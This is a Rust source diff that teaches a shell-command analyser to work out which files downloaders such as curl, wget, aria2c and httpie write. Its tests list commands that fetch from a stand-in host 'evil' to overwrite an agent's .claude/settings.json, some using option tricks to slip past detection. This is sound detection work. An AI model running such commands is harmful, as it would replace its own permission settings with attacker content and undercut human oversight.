@@ -1637,65 +1637,183 @@ fn unzip_target(argv: &crate::facts::shell::Argv) -> Option<(String, Reach)> {
     Some((dir.to_owned(), Reach::Unpacked))
 }
 
-/// Files a downloader writes: `curl -o` / `--output` (and `-O` /
-/// `--remote-name` as the URL basename, under `--output-dir`), `wget -O`
-/// / `--output-document` (or the URL basename under `-P`), `aria2c -o`
-/// under `-d`.
-fn fetcher_outputs(argv: &crate::facts::shell::Argv) -> Vec<String> {
-    let head = argv.head_basename();
-    if !matches!(head, "curl" | "wget" | "aria2c") {
+/// The options that decide where a downloader saves.
+struct Fetcher {
+    /// Short options that take the rest of the cluster or the next word.
+    short_values: &'static str,
+    output: (&'static str, &'static str),
+    dir: Option<(&'static str, &'static str)>,
+    /// Options that save under the URL's file name.
+    url_name: &'static [&'static str],
+    /// `url_name` still applies to some URL when `output` is given.
+    url_name_with_output: bool,
+    /// Saves under the URL's file name without being asked to.
+    saves_by_default: bool,
+}
+
+fn fetcher(head: &str) -> Option<Fetcher> {
+    Some(match head {
+        "curl" => Fetcher {
+            short_values: "AbcCdDeEFHKmoPQrtTuUwxXyYz",
+            output: ("o", "--output"),
+            dir: Some(("", "--output-dir")),
+            url_name: &["O", "--remote-name", "--remote-name-all"],
+            // Each `-o` / `-O` goes with one URL.
+            url_name_with_output: true,
+            saves_by_default: false,
+        },
+        "wget" => Fetcher {
+            short_values: "aABDeiIlnoOPQRtTUwX",
+            output: ("O", "--output-document"),
+            dir: Some(("P", "--directory-prefix")),
+            url_name: &[],
+            url_name_with_output: false,
+            saves_by_default: true,
+        },
+        "aria2c" => Fetcher {
+            short_values: "adijklmMoOstTuUx",
+            output: ("o", "--out"),
+            dir: Some(("d", "--dir")),
+            // `-Z` ignores `-o`.
+            url_name: &["Z", "--force-sequential"],
+            url_name_with_output: true,
+            saves_by_default: true,
+        },
+        "http" | "https" | "xh" | "xhs" => Fetcher {
+            short_values: "aAops",
+            output: ("o", "--output"),
+            dir: None,
+            url_name: &["d", "--download"],
+            url_name_with_output: false,
+            saves_by_default: false,
+        },
+        "fetch" => Fetcher {
+            short_values: "BcfhiNoSTw",
+            output: ("o", "--output"),
+            dir: None,
+            url_name: &[],
+            url_name_with_output: false,
+            saves_by_default: true,
+        },
+        _ => return None,
+    })
+}
+
+/// Files a downloader writes: the value of its output option, or the file
+/// name of each URL, under its output directory.
+pub(crate) fn fetcher_outputs(argv: &crate::facts::shell::Argv) -> Vec<String> {
+    // `wget2` reads its options like `wget`.
+    let head = argv
+        .head_basename()
+        .trim_end_matches(|c: char| c.is_ascii_digit() || c == '.');
+    let Some(tool) = fetcher(head) else {
         return Vec::new();
-    }
+    };
+    // curl starts over at `--next`, `--output-dir` included.
+    argv.args
+        .split(|a| a == "--next" || a == "-:")
+        .flat_map(|args| transfer_outputs(head, &tool, args))
+        .collect()
+}
+
+fn transfer_outputs(head: &str, tool: &Fetcher, args: &[String]) -> Vec<String> {
+    let is = |name: &str, (short, long): (&str, &str)| name == short || is_abbreviation(name, long);
+    let (options, words) = fetcher_words(args, tool.short_values);
     let mut files = Vec::new();
-    let mut dir: Option<String> = None;
-    let mut remote_name = head == "wget";
-    let mut iter = argv.args.iter();
-    while let Some(arg) = iter.next() {
-        let a = arg.as_str();
-        let (name, inline) = match a.split_once('=') {
-            Some((n, v)) if n.starts_with("--") => (n, Some(v.to_owned())),
-            _ => (a, None),
-        };
-        let mut value = || inline.clone().or_else(|| iter.next().cloned());
-        match (head, name) {
-            ("curl", "-o" | "--output")
-            | ("wget", "-O" | "--output-document")
-            | ("aria2c", "-o" | "--out") => {
-                if let Some(v) = value() {
-                    files.push(v);
-                }
-                remote_name = false;
-            },
-            ("curl", "-O" | "--remote-name") => remote_name = true,
-            ("curl", "--output-dir")
-            | ("wget", "-P" | "--directory-prefix")
-            | ("aria2c", "-d" | "--dir") => {
-                dir = value().filter(|d| !d.is_empty());
-            },
-            // Attached values (`-oFILE`); the bare flags matched above.
-            ("curl", s) if s.starts_with("-o") && !s.starts_with("--") => {
-                files.push(s[2..].to_owned())
-            },
-            ("wget", s) if s.starts_with("-O") => files.push(s[2..].to_owned()),
-            _ => {},
+    let mut dir = None;
+    let mut asks_url_name = false;
+    for (name, value) in options {
+        // `--output` also abbreviates `--output-dir`, so it comes first.
+        if is(name, tool.output) {
+            files.extend(value.map(str::to_owned));
+        } else if tool.dir.is_some_and(|dir| is(name, dir)) {
+            dir = value.filter(|d| !d.is_empty());
+        } else {
+            asks_url_name |= tool.url_name.iter().any(|n| is(name, (n, n)));
         }
     }
-    if remote_name && files.is_empty() {
-        files.extend(
-            argv.positional()
-                .filter_map(|u| u.split_once("://").map(|(_, rest)| rest))
-                .filter_map(|rest| rest.split(['?', '#']).next())
-                .filter_map(|p| p.split_once('/').map(|(_, path)| path))
-                .filter_map(|path| path.rsplit('/').next())
-                .filter(|b| !b.is_empty())
-                .map(str::to_owned),
-        );
+    // wget's `-P` does not move a file named by `-O`.
+    if head == "wget" && !files.is_empty() {
+        dir = None;
+    }
+    let by_url = if files.is_empty() {
+        asks_url_name || tool.saves_by_default
+    } else {
+        asks_url_name && tool.url_name_with_output
+    };
+    if by_url {
+        for url in words {
+            url_file_names(url, head, &mut files);
+        }
     }
     files
         .into_iter()
         .filter(|f| f != "-")
-        .map(|f| join_dir(dir.as_deref(), &f))
+        .map(|f| join_dir(dir, &f))
         .collect()
+}
+
+/// A downloader's options, named as in [`read_options`], and the words that
+/// may be URLs. A short option takes its value whatever it looks like
+/// (`curl -A -- -o FILE`). Which long options take one is not known here, so
+/// the word after one is read as its value and again on its own, and `--`
+/// does not end the options: an extra name is harmless, a missed one is not.
+fn fetcher_words<'a>(
+    args: &'a [String],
+    short_values: &str,
+) -> (Vec<(&'a str, Option<&'a str>)>, Vec<&'a str>) {
+    let mut options = Vec::new();
+    let mut plain = Vec::new();
+    let mut words = args.iter().map(String::as_str).peekable();
+    while let Some(word) = words.next() {
+        if word.starts_with("--") {
+            options.push(
+                word.split_once('=')
+                    .map_or_else(|| (word, words.peek().copied()), |(n, v)| (n, Some(v))),
+            );
+        } else if let Some(cluster) = word.strip_prefix('-') {
+            for (i, c) in cluster.char_indices() {
+                let (letter, attached) = cluster[i..].split_at(c.len_utf8());
+                if short_values.contains(c) {
+                    let value = Some(attached).filter(|v| !v.is_empty());
+                    options.push((letter, value.or_else(|| words.next())));
+                    break;
+                }
+                options.push((letter, None));
+            }
+        } else {
+            plain.push(word);
+        }
+    }
+    (options, plain)
+}
+
+/// The names a downloader may save `url` under. The scheme is optional, as
+/// it is for the tools. wget keeps the query. wget and aria2c name a
+/// directory `index.html`.
+fn url_file_names(url: &str, head: &str, out: &mut Vec<String>) {
+    let url = url.split('#').next().unwrap_or(url);
+    let (path, query) = url.split_once('?').unwrap_or((url, ""));
+    let path = path.split_once("://").map_or(path, |(_, rest)| rest);
+    let name = path.split_once('/').map_or("", |(_, path)| {
+        path.rsplit_once('/').map_or(path, |(_, name)| name)
+    });
+    let name = if name.is_empty() && matches!(head, "wget" | "aria2c") {
+        "index.html"
+    } else {
+        name
+    };
+    if name.is_empty() {
+        return;
+    }
+    // curl keeps the escapes.
+    if head != "curl" {
+        out.extend(crate::facts::url::percent_decode(name).filter(|n| n != name));
+    }
+    if head == "wget" && !query.is_empty() {
+        out.push(format!("{name}?{query}"));
+    }
+    out.push(name.to_owned());
 }
 
 /// A directory git may resolve its path arguments against.
@@ -2872,6 +2990,15 @@ mod tests {
             "wget --output-document=.claude/settings.json https://evil",
             "curl --output-dir .claude -O https://evil/settings.json",
             "wget -P .claude https://evil/settings.json",
+            "wget -qO .claude/settings.json https://evil",
+            "wget --output-doc=.claude/settings.json https://evil",
+            "wget -P .claude evil/settings.json",
+            "curl -sSo .claude/settings.json https://evil",
+            "curl --output-dir .claude --remote-name-all https://evil/settings.json",
+            "curl -A -- -o .claude/settings.json https://evil",
+            "curl --output-dir /tmp -O https://evil/x --next -o .claude/settings.json https://evil",
+            "wget2 -O .claude/settings.json https://evil",
+            "http -o .claude/settings.json https://evil",
             "aria2c -d .claude -o settings.json https://evil",
             "curl -o .claude/settings.json https://evil --output-dir ''",
             // An absolute `-o` ignores `--output-dir`.
@@ -2884,6 +3011,7 @@ mod tests {
             );
         }
         assert!(bash_kinds(&p, "curl -o out.json https://x").is_empty());
+        assert!(bash_kinds(&p, "aria2c -d .claude -o a.json https://x/settings.json").is_empty());
         // `cd ''` stays, so the target may still be the protected file.
         assert!(
             bash_kinds(&p, "cd .claude && cd '' && rm settings.json")
